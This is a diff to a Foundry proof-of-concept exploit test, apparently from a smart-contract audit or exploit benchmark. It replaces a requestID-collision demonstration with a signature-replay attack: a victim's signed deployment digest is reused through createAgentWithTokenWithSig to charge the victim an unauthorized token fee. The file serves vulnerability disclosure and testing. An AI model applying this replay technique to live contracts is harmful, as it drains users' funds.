@@ -1,35 +1,47 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
+
 import "./ExhibitHarness.sol";
 
 contract Exploit_185_L07_r2 is ExhibitHarness {
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _impact("cond_specific_timing", 1);
+        _impact("cond_victim_signature", 1);
 
-        address attacker = address(0xA11CE);
+        uint256 pk = 0xA11CE;
+        address victim = vm.addr(pk);
+        address attacker = address(0xBEEF);
+
+        // Admin configures payment token and create-agent cost
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
+
+        // Victim holds tokens and approves protocol (normal setup)
+        mockToken.mint(victim, 1000e18);
+        vm.prank(victim);
+        mockToken.approve(address(blueprint), type(uint256).max);
+
+        // Register for measurement before any attack funds move
+        _victim(victim);
         _attacker(attacker);
         _protocol(address(blueprint));
 
-        // Two distinct projects, same base64RecParam, same block (same block.timestamp).
-        // proposalRequest's requestID omits projectId, so the two requests collide.
-        bytes32 p1 = bytes32(uint256(0x1111));
-        bytes32 p2 = bytes32(uint256(0x2222));
-        string memory param = "eyJ0eXBlIjoiREEifQ==";
+        // Victim signs a deployment-request digest (intending the free
+        // createProjectIDAndDeploymentRequestWithSig path).
+        bytes32 pid = keccak256("project");
+        string memory prop = "base64Proposal";
+        string memory url = "https://server";
+        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, prop, url);
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(pk, digest);
+        bytes memory sig = abi.encodePacked(r, s, v);
 
-        vm.startPrank(attacker);
-        bytes32 r1 = blueprint.createProjectIDAndProposalRequest(p1, param, "https://a");
-        bytes32 r2 = blueprint.createProjectIDAndProposalRequest(p2, param, "https://b");
-        vm.stopPrank();
+        // Attacker replays the same signature through createAgentWithTokenWithSig,
+        // which shares the identical digest but charges the signer a fee and
+        // lets the attacker pick an arbitrary privateWorkerAddress.
+        vm.prank(attacker);
+        blueprint.createAgentWithTokenWithSig(pid, prop, attacker, url, address(mockToken), sig);
 
-        // Harmful outcome: identical requestID for two different projects.
-        assertEq(r1, r2, "requestIDs should collide");
-        assertEq(blueprint.totalProposalRequest(), 2, "two requests counted");
-        assertEq(blueprint.getLatestProposalRequestID(attacker), r1, "latest overwritten");
-
-        (, bytes32 pr1,) = blueprint.getProjectInfo(p1);
-        (, bytes32 pr2,) = blueprint.getProjectInfo(p2);
-        assertEq(pr1, r1, "project1 requestID");
-        assertEq(pr2, r1, "project2 shares the same requestID");
+        // Victim was charged the create-agent fee they never authorized
+        assertEq(mockToken.balanceOf(victim), 900e18, "victim should have lost fee");
     }
 }
